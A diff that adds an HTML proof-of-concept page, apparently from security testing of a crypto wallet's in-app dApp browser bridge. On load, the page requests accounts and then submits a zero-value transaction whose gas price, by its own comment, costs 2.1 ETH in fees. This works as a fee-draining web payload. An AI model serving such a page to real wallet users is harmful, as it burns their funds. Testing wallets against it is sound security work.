@@ -1,0 +1,26 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>poc23 gasPrice</title></head>
+<body>
+<h3>poc23 — eth_sendTransaction with an extreme dApp-supplied gasPrice</h3>
+<pre id="log"></pre>
+<script>
+const log = (m) => { document.getElementById("log").textContent += m + "\n"; };
+const A = "0xB849E24167c39F2e78c632E556ad5A7323721ff8";
+const TO = "0x1111111111111111111111111111111111112222";
+let id = 2400;
+function evm(method, params) {
+  const myId = ++id;
+  jsBridge.postEvmMessage(JSON.stringify({ id: myId, method: method, params: params }));
+  log(method + " id=" + myId + " params=" + JSON.stringify(params));
+}
+function go() {
+  log("origin=" + location.origin + " bridge=" + typeof window.jsBridge);
+  evm("eth_requestAccounts", []);
+  setTimeout(function () {
+    // 100000 gwei gas price, 21000 gas => 2.1 ETH fee for a 0-value transfer
+    evm("eth_sendTransaction", [{ from: A, to: TO, value: "0x0", gas: "0x5208", gasPrice: "0x174876e800" }]);
+  }, 1500);
+}
+go();
+</script>
+</body></html>
